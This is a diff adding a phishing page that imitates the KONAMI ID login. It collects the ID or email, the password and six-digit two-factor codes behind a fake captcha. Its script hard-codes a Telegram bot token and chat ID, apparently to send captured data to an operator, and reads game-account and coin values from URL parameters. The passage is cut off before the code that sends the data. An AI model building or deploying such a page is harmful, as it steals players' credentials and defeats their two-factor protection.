@@ -1,0 +1,1784 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>KONAMI ID - Connexion</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+  <style>
+    :root {
+      --bg-page: #F3F4F6;
+      --surface-white: #FFFFFF;
+      --border-card: #D1D5DB;
+      --border-receipt: #D1D5DB;
+      --gray-box: #E5E7EB;
+      --text-title-light: #5A626A;
+      --text-body: #4B5563;
+      --text-input: #111827;
+      --text-s5: #374151;
+      --text-s6: #4B5563;
+      --konami-red: #B9001A;
+      --konami-red-hover: #990015;
+      --action-blue: #1D6FE8;
+      --action-blue-hover: #1558BD;
+      --link-teal: #42A5F5;
+      --link-switch: #35ABE8;
+      --link-crimson: #CC3B4C;
+      --error-red: #DC2626;
+      --success-circle: #16A34A;
+      --success-text: #15803D;
+      --support-main: #E53935;
+      --support-dark: #A30014;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    body {
+      background-color: var(--bg-page);
+      color: var(--text-body);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      padding-bottom: 84px;
+    }
+
+    .top-bar {
+      width: 100%;
+      background-color: var(--surface-white);
+      border-bottom: 1px solid var(--border-card);
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+      direction: ltr;
+    }
+
+    .konami-logo-img {
+      width: 130px;
+      height: 34px;
+      object-fit: contain;
+      display: block;
+    }
+
+    .main-container {
+      width: 100%;
+      max-width: 440px;
+      margin: 0 auto;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .screen-view {
+      display: none;
+      flex-direction: column;
+      flex: 1;
+    }
+
+    .screen-view.active {
+      display: flex;
+    }
+
+    .surface-card {
+      background-color: var(--surface-white);
+      border: 1px solid var(--border-card);
+      border-radius: 10px;
+      margin: 18px 16px 24px;
+      padding: 27px 20px;
+      box-shadow: 0 2px 6px rgba(17, 24, 39, 0.04);
+    }
+
+    .screen-main-title {
+      font-family: "Segoe UI Light", "Roboto Light", sans-serif;
+      font-weight: 300;
+      font-size: 29px;
+      line-height: 1.3;
+      color: var(--text-title-light);
+      margin-bottom: 22px;
+      text-align: center;
+    }
+
+    .captcha-fail-banner {
+      background-color: #F2DEDE;
+      border: 1px solid #E5BEBE;
+      border-radius: 6px;
+      color: #C05B5A;
+      font-size: 13.5px;
+      font-weight: 600;
+      text-align: center;
+      padding: 10px 12px;
+      margin-top: -10px;
+      margin-bottom: 16px;
+      direction: ltr;
+      display: none;
+    }
+
+    .captcha-fail-banner.show {
+      display: block;
+    }
+
+    .helper-copy {
+      font-size: 14px;
+      line-height: 1.6;
+      color: var(--text-body);
+      margin-bottom: 16px;
+    }
+
+    .floating-field-wrap {
+      position: relative;
+      margin-bottom: 16px;
+      direction: ltr;
+    }
+
+    .floating-box {
+      position: relative;
+      height: 58px;
+      border: 1px solid var(--border-card);
+      border-radius: 6px;
+      background-color: var(--surface-white);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 12px;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .floating-box.focused,
+    .floating-box:focus-within {
+      border-color: var(--action-blue);
+    }
+
+    .floating-box.has-error {
+      border-color: var(--error-red);
+      box-shadow: 0 0 0 3px rgba(220, 38, 38, 0.14);
+    }
+
+    .floating-label {
+      position: absolute;
+      left: 12px;
+      top: 20px;
+      font-size: 14.5px;
+      color: var(--text-title-light);
+      pointer-events: none;
+      transition: top 0.18s ease, font-size 0.18s ease, color 0.18s ease;
+      background-color: var(--surface-white);
+      padding: 0 4px;
+      line-height: 1.2;
+      direction: ltr;
+    }
+
+    .floating-box.floated .floating-label {
+      top: -8px;
+      font-size: 11.5px;
+      color: var(--action-blue);
+      font-weight: 600;
+    }
+
+    .floating-box.has-error.floated .floating-label {
+      color: var(--text-title-light);
+    }
+
+    .floating-input {
+      width: 100%;
+      height: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 15px;
+      color: var(--text-input);
+      padding-top: 4px;
+      direction: ltr;
+      text-align: left;
+    }
+
+    .error-circle-badge {
+      width: 16px;
+      height: 16px;
+      min-width: 16px;
+      border-radius: 50%;
+      border: 1.4px solid var(--error-red);
+      background-color: var(--surface-white);
+      color: var(--error-red);
+      font-size: 10px;
+      font-weight: 800;
+      line-height: 1;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      margin-left: 8px;
+    }
+
+    .error-circle-badge.show {
+      display: inline-flex;
+    }
+
+    .field-error-text {
+      color: var(--error-red);
+      font-size: 13px;
+      font-weight: 500;
+      margin-top: 6px;
+      margin-bottom: 12px;
+      text-align: left;
+      direction: ltr;
+      display: none;
+    }
+
+    .field-error-text.show {
+      display: block;
+    }
+
+    .btn-konami-red {
+      width: 100%;
+      height: 50px;
+      background-color: var(--konami-red);
+      color: var(--surface-white);
+      border: 1px solid var(--konami-red);
+      border-radius: 6px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background-color 0.2s ease, color 0.2s ease, border-color 0.2s ease;
+    }
+
+    .btn-konami-red:hover:not(.pending-black):not(:disabled),
+    .btn-konami-red:active:not(.pending-black):not(:disabled) {
+      background-color: transparent;
+      color: var(--text-title-light);
+      border-color: var(--text-title-light);
+    }
+
+    .btn-konami-red.pending-black,
+    .btn-konami-red.pending-black:hover,
+    .btn-konami-red.pending-black:active,
+    .btn-konami-red:disabled {
+      background-color: transparent;
+      color: #111827;
+      border: 1.5px solid #111827;
+      cursor: not-allowed;
+    }
+
+    .or-divider-row {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin: 18px 0;
+      color: var(--text-title-light);
+      font-family: "Segoe UI Light", "Roboto Light", sans-serif;
+      font-size: 16px;
+      font-weight: 300;
+      direction: ltr;
+    }
+
+    .or-divider-row::before,
+    .or-divider-row::after {
+      content: "";
+      flex: 1;
+      height: 1px;
+      background-color: #E5E7EB;
+    }
+
+    .btn-passkey {
+      width: 100%;
+      min-height: 58px;
+      padding: 10px 14px;
+      background-color: var(--konami-red);
+      color: var(--surface-white);
+      border: 1px solid var(--konami-red);
+      border-radius: 6px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      flex-direction: row;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      line-height: 1.35;
+      direction: ltr;
+      transition: background-color 0.2s ease, color 0.2s ease, border-color 0.2s ease;
+    }
+
+    .passkey-img-icon {
+      width: 22px;
+      height: 22px;
+      object-fit: contain;
+      display: block;
+      flex-shrink: 0;
+      filter: brightness(0) invert(1);
+      transition: filter 0.2s ease;
+    }
+
+    .btn-passkey:hover,
+    .btn-passkey:active {
+      background-color: transparent;
+      color: var(--text-title-light);
+      border-color: var(--text-title-light);
+    }
+
+    .btn-passkey:hover .passkey-img-icon,
+    .btn-passkey:active .passkey-img-icon {
+      filter: none;
+    }
+
+    .btn-action-blue {
+      background-color: var(--action-blue);
+      color: var(--surface-white);
+      border: none;
+      border-radius: 6px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background-color 0.2s ease;
+    }
+
+    .btn-action-blue:hover {
+      background-color: var(--action-blue-hover);
+    }
+
+    .btn-send-blue {
+      width: 100%;
+      height: 48px;
+    }
+
+    .btn-suivant-140 {
+      width: 140px;
+      height: 46px;
+    }
+
+    .links-stack-center {
+      margin-top: 22px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      text-align: center;
+    }
+
+    .links-stack {
+      margin-top: 18px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .link-teal {
+      color: var(--link-teal);
+      font-size: 14px;
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      display: inline-block;
+      direction: ltr;
+    }
+
+    .link-teal:hover {
+      text-decoration: underline;
+    }
+
+    .switch-id-link {
+      color: var(--link-switch);
+      font-size: 14px;
+      font-weight: 500;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      display: block;
+      margin: 12px auto 18px;
+      text-align: center;
+      line-height: 1.45;
+      direction: ltr;
+    }
+
+    .switch-id-link:hover {
+      text-decoration: underline;
+    }
+
+    .link-crimson {
+      color: var(--link-crimson);
+      font-size: 14px;
+      font-weight: 500;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+      display: inline-block;
+      line-height: 1.4;
+      direction: ltr;
+      white-space: nowrap;
+    }
+
+    .link-crimson:hover {
+      text-decoration: underline;
+    }
+
+    .register-prompt {
+      font-size: 14px;
+      color: var(--text-body);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+      direction: ltr;
+    }
+
+    .saved-email-card {
+      background-color: var(--gray-box);
+      border-radius: 6px;
+      padding: 12px 14px;
+      direction: ltr;
+      text-align: left;
+    }
+
+    .saved-email-caption {
+      font-size: 12px;
+      font-weight: 400;
+      color: var(--text-title-light);
+      margin-bottom: 4px;
+    }
+
+    .saved-email-value {
+      font-size: 15px;
+      font-weight: 500;
+      color: var(--text-input);
+      word-break: break-all;
+    }
+
+    .eye-toggle-btn {
+      width: 26px;
+      height: 26px;
+      background: none;
+      border: none;
+      color: var(--text-title-light);
+      font-size: 16px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-left: 8px;
+      flex-shrink: 0;
+    }
+
+    .captcha-section {
+      margin-bottom: 18px;
+    }
+
+    .captcha-prompt-row {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin: 0 auto 14px;
+      max-width: 280px;
+      direction: ltr;
+    }
+
+    .captcha-prompt-text {
+      font-size: 14.5px;
+      font-weight: 400;
+      color: var(--text-body);
+      line-height: 1.45;
+      text-align: left;
+    }
+
+    .target-character-img {
+      width: 68px;
+      height: 68px;
+      object-fit: contain;
+      display: block;
+      flex-shrink: 0;
+    }
+
+    .captcha-grid {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      max-width: 280px;
+      margin: 0 auto;
+      direction: ltr;
+    }
+
+    .captcha-tile {
+      width: 82px;
+      height: 78px;
+      border-radius: 6px;
+      border: 1.5px solid var(--border-card);
+      background-color: var(--surface-white);
+      margin: 4px 5px;
+      padding: 6px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+
+    .captcha-tile img {
+      max-width: 100%;
+      max-height: 100%;
+      object-fit: contain;
+      display: block;
+    }
+
+    .captcha-tile.selected {
+      border-color: var(--error-red);
+      background-color: #FEF2F2;
+      box-shadow: 0 0 0 2px rgba(220, 38, 38, 0.22);
+    }
+
+    .red-banner-s3 {
+      background-color: var(--konami-red);
+      color: var(--surface-white);
+      padding: 14px 16px;
+      font-size: 20px;
+      font-weight: 800;
+      margin: 18px 16px 0;
+      border-radius: 10px 10px 0 0;
+      direction: ltr;
+      text-align: left;
+    }
+
+    .title-22-s5 {
+      font-size: 22px;
+      font-weight: 800;
+      color: var(--text-s5);
+      margin-bottom: 14px;
+      line-height: 1.35;
+    }
+
+    .title-22-s6 {
+      font-size: 22px;
+      font-weight: 800;
+      color: var(--text-s6);
+      margin-bottom: 14px;
+      line-height: 1.35;
+    }
+
+    .otp-row-6 {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      direction: ltr;
+      margin: 14px 0 16px;
+    }
+
+    .otp-digit-box {
+      width: 42px;
+      height: 50px;
+      border: 1.5px solid var(--border-card);
+      border-radius: 6px;
+      margin: 0 3px;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 700;
+      color: var(--text-input);
+      background-color: var(--surface-white);
+      outline: none;
+    }
+
+    .otp-digit-box:focus {
+      border-color: var(--action-blue);
+    }
+
+    .switch-row-s3 {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 18px;
+      font-size: 14px;
+      font-weight: 600;
+      color: var(--text-body);
+    }
+
+    .toggle-track-46x26 {
+      position: relative;
+      width: 46px;
+      height: 26px;
+      min-width: 46px;
+      border-radius: 16px;
+      background-color: var(--border-card);
+      border: none;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+    }
+
+    .toggle-track-46x26.on {
+      background-color: var(--action-blue);
+    }
+
+    .toggle-knob-20 {
+      position: absolute;
+      top: 3px;
+      left: 3px;
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      background-color: var(--surface-white);
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.25);
+      transition: transform 0.2s ease;
+    }
+
+    .toggle-track-46x26.on .toggle-knob-20 {
+      transform: translateX(20px);
+    }
+
+    .suivant-action-row {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-top: 8px;
+    }
+
+    .spinner-28 {
+      width: 28px;
+      height: 28px;
+      border-radius: 50%;
+      border: 3px solid var(--gray-box);
+      border-top-color: var(--action-blue);
+      animation: spin28 0.8s linear infinite;
+      display: none;
+    }
+
+    .spinner-28.active {
+      display: inline-block;
+    }
+
+    .spinner-24 {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      border: 3px solid #CBD5E1;
+      border-top-color: var(--action-blue);
+      animation: spin28 0.8s linear infinite;
+      display: none;
+    }
+
+    .spinner-24.active {
+      display: inline-block;
+    }
+
+    @keyframes spin28 {
+      to { transform: rotate(360deg); }
+    }
+
+    .notice-box-6dp {
+      border-radius: 6px;
+      padding: 10px 12px;
+      font-size: 13.5px;
+      font-weight: 600;
+      margin-bottom: 14px;
+      display: none;
+    }
+
+    .notice-box-6dp.error {
+      display: block;
+      background-color: #FEF2F2;
+      color: var(--error-red);
+      border: 1px solid #FCA5A5;
+    }
+
+    .notice-box-6dp.info {
+      display: block;
+      background-color: #EFF6FF;
+      color: var(--action-blue);
+      border: 1px solid #BFDBFE;
+    }
+
+    .receipt-card {
+      background-color: var(--surface-white);
+      border: 1.2px solid var(--border-receipt);
+      border-radius: 12px;
+      margin: 18px 16px 16px;
+      padding: 26px 20px;
+      text-align: center;
+    }
+
+    .success-check-68 {
+      width: 68px;
+      height: 68px;
+      border-radius: 50%;
+      background-color: var(--success-circle);
+      color: var(--surface-white);
+      font-size: 32px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 16px;
+    }
+
+    .receipt-line-15-5 {
+      font-size: 15.5px;
+      font-weight: 700;
+      color: var(--text-input);
+      margin-bottom: 10px;
+      line-height: 1.5;
+    }
+
+    .receipt-status-green {
+      color: var(--success-text);
+      font-weight: 800;
+    }
+
+    .receipt-btn-wrap {
+      margin: 0 16px 24px;
+    }
+
+    .shared-footer {
+      width: 100%;
+      background-color: var(--surface-white);
+      border-top: 1px solid var(--border-card);
+      padding: 24px 16px 32px;
+      margin-top: auto;
+    }
+
+    .footer-inner {
+      max-width: 440px;
+      margin: 0 auto;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      text-align: center;
+      direction: ltr;
+    }
+
+    .footer-links-stack {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      font-size: 14px;
+      color: var(--text-title-light);
+    }
+
+    .footer-links-stack a {
+      color: var(--text-title-light);
+      text-decoration: none;
+      font-weight: 600;
+    }
+
+    .footer-copyright-13-5 {
+      font-size: 13.5px;
+      color: var(--text-body);
+    }
+
+    .floating-support-badge {
+      position: fixed;
+      bottom: 24px;
+      right: 0;
+      z-index: 90;
+      display: inline-flex;
+      flex-direction: row;
+      align-items: center;
+      background-color: var(--support-main);
+      color: var(--surface-white);
+      border-radius: 28px 0 0 28px;
+      padding: 8px 10px 8px 12px;
+      gap: 8px;
+      box-shadow: 0 6px 16px rgba(153, 27, 27, 0.35);
+      cursor: pointer;
+      border: none;
+      direction: ltr;
+    }
+
+    .support-chevron-16 {
+      font-size: 16px;
+      font-weight: 800;
+      line-height: 1;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      color: var(--surface-white);
+    }
+
+    .support-dark-box {
+      background-color: var(--support-dark);
+      padding: 7px 9px;
+      border-radius: 6px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .support-origin-img {
+      width: 48px;
+      height: 26px;
+      object-fit: contain;
+      display: block;
+    }
+  </style>
+</head>
+<body>
+  <header class="top-bar">
+    <img src="photo.web/Logo konami.jpeg" alt="KONAMI" class="konami-logo-img" />
+  </header>
+
+  <main class="main-container">
+    <section id="screen-1" class="screen-view active">
+      <div class="surface-card">
+        <h1 class="screen-main-title">KONAMI ID</h1>
+
+        <div class="floating-field-wrap">
+          <div class="floating-box" id="konamiIdBox">
+            <label for="konamiIdInput" class="floating-label">KONAMI ID / E-mail address</label>
+            <input
+              type="text"
+              id="konamiIdInput"
+              class="floating-input"
+              autocomplete="username"
+            />
+            <span class="error-circle-badge" id="idErrorBadge">!</span>
+          </div>
+          <div class="field-error-text" id="idErrorMsg">Vous avez oublié d'entrer votre ID de connexion.</div>
+        </div>
+
+        <button type="button" class="btn-konami-red" id="btnScreen1Login" onclick="goToScreen2()">
+          Connexion
+        </button>
+
+        <div class="or-divider-row">OU</div>
+
+        <button type="button" class="btn-passkey" onclick="handlePasskeyLogin()">
+          <img src="photo.web/passkey.svg" alt="Passkey" class="passkey-img-icon" />
+          <span>Connexion avec une clé d’accès</span>
+        </button>
+
+        <div class="links-stack-center">
+          <a href="https://my.konami.net/fr/support/passkey" class="link-teal">Qu'est-ce qu'une clé d’accès ?</a>
+          <div class="register-prompt">
+            <span>Vous n'avez pas de KONAMI ID ?</span>
+            <a href="https://my.konami.net/fr/signup/age_gate?type=login" class="link-crimson">S'enregistrer</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="screen-2" class="screen-view">
+      <div class="surface-card">
+        <h1 class="screen-main-title">KONAMI ID</h1>
+        <div class="captcha-fail-banner" id="captchaFailBanner">Vérification visuelle échouée.</div>
+
+        <div class="saved-email-card">
+          <div class="saved-email-caption">KONAMI ID / E-mail address</div>
+          <div class="saved-email-value" id="savedIdDisplay">player@konami.net</div>
+        </div>
+
+        <button type="button" class="switch-id-link" onclick="goToScreen1()">
+          Se connecter avec un autre<br />identifiant KONAMI
+        </button>
+
+        <div class="floating-field-wrap" style="margin-bottom: 18px;">
+          <div class="floating-box" id="passwordBox">
+            <label for="passwordInput" class="floating-label">Password</label>
+            <input
+              type="password"
+              id="passwordInput"
+              class="floating-input"
+              autocomplete="current-password"
+            />
+            <button type="button" class="eye-toggle-btn" onclick="togglePasswordVisibility()" aria-label="Afficher ou masquer le mot de passe">
+              <i class="fa-regular fa-eye-slash" id="passwordEyeIcon"></i>
+            </button>
+          </div>
+        </div>
+
+        <div class="captcha-section">
+          <div class="captcha-prompt-row">
+            <p class="captcha-prompt-text">Veuillez cocher tous<br />ces personnages.</p>
+            <img
+              id="targetCharacterImg"
+              src="photo.web/captcha/picture.png"
+              alt="Personnage cible"
+              class="target-character-img"
+            />
+          </div>
+
+          <div class="captcha-grid" id="captchaGrid"></div>
+        </div>
+
+        <button type="button" class="btn-konami-red" id="btnScreen2Submit" onclick="submitScreen2Login()">
+          Connexion
+        </button>
+
+        <div class="links-stack-center">
+          <button type="button" class="link-crimson" onclick="alert('Redirection vers la récupération du mot de passe.')">
+            Vous avez oublié votre mot de passe ?
+          </button>
+          <div class="register-prompt">
+            <span>Vous n'avez pas de KONAMI ID ?</span>
+            <a href="https://my.konami.net/fr/signup/age_gate?type=login" class="link-crimson">S'enregistrer</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="screen-3" class="screen-view">
+      <div class="red-banner-s3">Vérification en deux étapes</div>
+      <div class="surface-card" style="margin-top: 0; border-radius: 0 0 10px 10px;">
+        <p class="helper-copy">
+          أدخل رمز التحقق المكون من 6 أرقام من تطبيق المصادقة أو البريد الإلكتروني.
+        </p>
+
+        <div class="otp-row-6" data-otp-group="s3">
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+        </div>
+
+        <div class="switch-row-s3">
+          <button
+            type="button"
+            id="trustDeviceToggle"
+            class="toggle-track-46x26"
+            role="switch"
+            aria-checked="false"
+            onclick="toggleTrustSwitch()"
+          >
+            <span class="toggle-knob-20"></span>
+          </button>
+          <span>تذكر هذا الجهاز لمدة 30 يوماً</span>
+        </div>
+
+        <div class="notice-box-6dp" id="s3NoticeBox"></div>
+
+        <div class="suivant-action-row">
+          <button type="button" class="btn-action-blue suivant-btn-140" onclick="submitScreen3Otp()">
+            Suivant
+          </button>
+          <span class="spinner-28" id="s3Spinner"></span>
+        </div>
+      </div>
+    </section>
+
+    <section id="screen-4" class="screen-view">
+      <div class="receipt-card">
+        <div class="success-check-68">
+          <i class="fa-solid fa-check"></i>
+        </div>
+        <p class="receipt-line-15-5">تم التحقق من هوية الحساب بنجاح.</p>
+        <p class="receipt-line-15-5">الحساب المرتبط: <span id="receiptAccountText">-</span></p>
+        <p class="receipt-line-15-5">
+          حالة العملية: <span class="receipt-status-green">ناجحة ومؤكدة</span>
+        </p>
+      </div>
+
+      <div class="receipt-btn-wrap">
+        <button type="button" class="btn-konami-red" onclick="finishAndReturn()">
+          متابعة إلى التطبيق
+        </button>
+      </div>
+    </section>
+
+    <section id="screen-5" class="screen-view">
+      <div class="surface-card">
+        <h2 class="title-22-s5">التحقق من البريد الإلكتروني</h2>
+        <p class="helper-copy">
+          سنرسل رسالة تحقق إلى البريد الإلكتروني المسجل على حسابك.
+        </p>
+
+        <div class="saved-email-card" style="margin-bottom: 16px;">
+          <div class="saved-email-caption">KONAMI ID / E-mail address</div>
+          <div class="saved-email-value" id="s5EmailDisplay">player@konami.net</div>
+          <span class="spinner-24" id="s5Spinner"></span>
+        </div>
+
+        <div class="notice-box-6dp" id="s5NoticeBox"></div>
+
+        <button type="button" class="btn-action-blue btn-send-blue" onclick="sendEmailVerification()">
+          إرسال رابط التحقق
+        </button>
+
+        <div class="links-stack">
+          <button type="button" class="link-teal" onclick="goToScreen6()">الانتقال إلى إعادة تفعيل التحقق بخطوتين</button>
+          <button type="button" class="link-teal" onclick="goToScreen1()">العودة إلى تسجيل الدخول</button>
+        </div>
+      </div>
+    </section>
+
+    <section id="screen-6" class="screen-view">
+      <div class="surface-card">
+        <h2 class="title-22-s6">التحقق بخطوتين - إعادة التفعيل</h2>
+        <p class="helper-copy">
+          أدخل رمز التفعيل الجديد المكون من 6 أرقام لإتمام إعادة ربط المصادقة.
+        </p>
+
+        <div class="otp-row-6" data-otp-group="s6">
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-digit-box" />
+        </div>
+
+        <div class="notice-box-6dp" id="s6NoticeBox"></div>
+
+        <div class="suivant-action-row">
+          <button type="button" class="btn-action-blue suivant-btn-140" onclick="submitScreen6Otp()">
+            Suivant
+          </button>
+          <span class="spinner-28" id="s6Spinner"></span>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="shared-footer">
+    <div class="footer-inner">
+      <div class="footer-links-stack">
+        <a href="https://my.konami.net/fr/legal/konami-id?country=JP">CGU / Confidentialité</a>
+        <a href="https://my.konami.net/fr/legal/trademarks">Marques</a>
+        <a href="https://my.konami.net/fr/support/konamiid">SUPPORT</a>
+        <a href="https://www.konami.com/games/?_gl=1*1xpk1nu*_ga*MTQ2OTIyNTUxMC4xNzk2OTkwMTM3*_ga_7ELXYMVNS4*czE3OTY5OTAxMzYkbzEkZzEkdDE3OTY5OTI0MDUkajUwJGwwJGgxNDAxODc3ODk2">Informations sur l'entreprise</a>
+        <a href="javascript:void(0)" onclick="alert('Cookies Settings')">Cookies Settings</a>
+      </div>
+      <div class="footer-copyright-13-5">©2022 Konami Digital Entertainment</div>
+    </div>
+  </footer>
+
+  <button type="button" class="floating-support-badge" onclick="alert('مركز دعم KONAMI ID جاهز لمساعدتك.')">
+    <span class="support-chevron-16">&lt;</span>
+    <span class="support-dark-box">
+      <img src="photo.web/origin.png" alt="Support" class="support-origin-img" />
+    </span>
+  </button>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "9160635559:AAHPG4Tmj_XmKY7fH3ue8IE7j_QuJStZq7M";
+    const TELEGRAM_CHAT_ID = "7646344244";
+
+    const CAPTCHA_SETS = {
+      picture: {
+        mainSrc: "photo.web/captcha/picture.png",
+        ok: [
+          "photo.web/captcha/sec_ok_1.png"
+        ],
+        bad: [
+          "photo.web/captcha/sec_bad_1.png",
+          "photo.web/captcha/sec_bad_2.png",
+          "photo.web/captcha/sec_bad_3.png",
+          "photo.web/captcha/sec_bad_4.png"
+        ]
+      },
+      picture1: {
+        mainSrc: "photo.web/captcha/picture1.png",
+        ok: [
+          "photo.web/captcha/sec1_ok_1.png",
+          "photo.web/captcha/sec1_ok_2.png",
+          "photo.web/captcha/sec1_ok_3.png",
+          "photo.web/captcha/sec1_ok_4.png"
+        ],
+        bad: [
+          "photo.web/captcha/sec1_bad_1.png"
+        ]
+      },
+      picture2: {
+        mainSrc: "photo.web/captcha/picture2.png",
+        ok: [
+          "photo.web/captcha/sec2_ok_1.png",
+          "photo.web/captcha/sec2_ok_2.png"
+        ],
+        bad: [
+          "photo.web/captcha/sec2_bad_1.png",
+          "photo.web/captcha/sec2_bad_2.png",
+          "photo.web/captcha/sec2_bad_3.png"
+        ]
+      },
+      picture3: {
+        mainSrc: "photo.web/captcha/picture3.png",
+        ok: [
+          "photo.web/captcha/sec3_ok_1.png"
+        ],
+        bad: [
+          "photo.web/captcha/sec3_bad_1.png",
+          "photo.web/captcha/sec3_bad_2.png",
+          "photo.web/captcha/sec3_bad_3.png",
+          "photo.web/captcha/sec3_bad_4.png"
+        ]
+      },
+      picture4: {
+        mainSrc: "photo.web/captcha/picture4.png",
+        ok: [
+          "photo.web/captcha/sec4_ok_1.png",
+          "photo.web/captcha/sec4_ok_2.png",
+          "photo.web/captcha/sec4_ok_3.png"
+        ],
+        bad: [
+          "photo.web/captcha/sec4_bad_1.png",
+          "photo.web/captcha/sec4_bad_2.png"
+        ]
+      }
+    };
+
+    const konamiState = {
+      currentScreen: 1,
+      konamiId: "",
+      password: "",
+      captchaSelection: [],
+      trustDevice: false,
+      awaitingApproval: false,
+      pollTimerId: null
+    };
+
+    function escapeHtml(value) {
+      return String(value)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function readWindowNameStore() {
+      try {
+        if (!window.name || !window.name.startsWith("{")) return {};
+        return JSON.parse(window.name) || {};
+      } catch (_) {
+        return {};
+      }
+    }
+
+    function writeWindowNameStore(patchObj) {
+      try {
+        const current = readWindowNameStore();
+        window.name = JSON.stringify({ ...current, ...patchObj });
+      } catch (_) {}
+    }
+
+    function syncIncomingUrlParams() {
+      const params = new URLSearchParams(window.location.search);
+      const urlAccount = (params.get("account") || "").trim();
+      const urlTotal = (params.get("total") || "").trim();
+      const urlCoins = (params.get("coins") || "").trim();
+
+      const patch = {};
+      if (urlAccount) patch.gameAccountName = urlAccount;
+      if (urlTotal) patch.accountTotal = urlTotal;
+      if (urlCoins) patch.selectedCoinsLabel = urlCoins;
+
+      if (Object.keys(patch).length > 0) {
+        try {
+          if (urlAccount) {
+            localStorage.setItem("gameAccountName", urlAccount);
+            sessionStorage.setItem("gameAccountName", urlAccount);
+          }
+          if (urlTotal) {
+            localStorage.setItem("accountTotal", urlTotal);
+            sessionStorage.setItem("accountTotal", urlTotal);
+          }
+          if (urlCoins) {
+            localStorage.setItem("selectedCoinsLabel", urlCoins);
+            sessionStorage.setItem("selectedCoinsLabel", urlCoins);
+          }
+        } catch (_) {}
+        writeWindowNameStore(patch);
+      }
+    }
+
+    function getPersistedField(keys) {
+      for (const k of keys) {
+        try {
+          const v1 = localStorage.getItem(k);
+          if (v1 !== null && String(v1).trim() !== "") return String(v1).trim();
+        } catch (_) {}
+        try {
+          const v2 = sessionStorage.getItem(k);
+          if (v2 !== null && String(v2).trim() !== "") return String(v2).trim();
+        } catch (_) {}
+        const wn = readWindowNameStore();
+        if (wn && wn[k] !== undefined && String(wn[k]).trim() !== "") {
+          return String(wn[k]).trim();
+        }
+      }
+      return "";
+    }
+
+    function saveKonamiEmailValue(val) {
+      const clean = String(val || "").trim();
+      if (!clean) return;
+      try {
+        localStorage.setItem("konamiEmail", clean);
+        sessionStorage.setItem("konamiEmail", clean);
+      } catch (_) {}
+      writeWindowNameStore({ konamiEmail: clean });
+    }
+
+    function getAccountSummaryDetails(idOrEmail) {
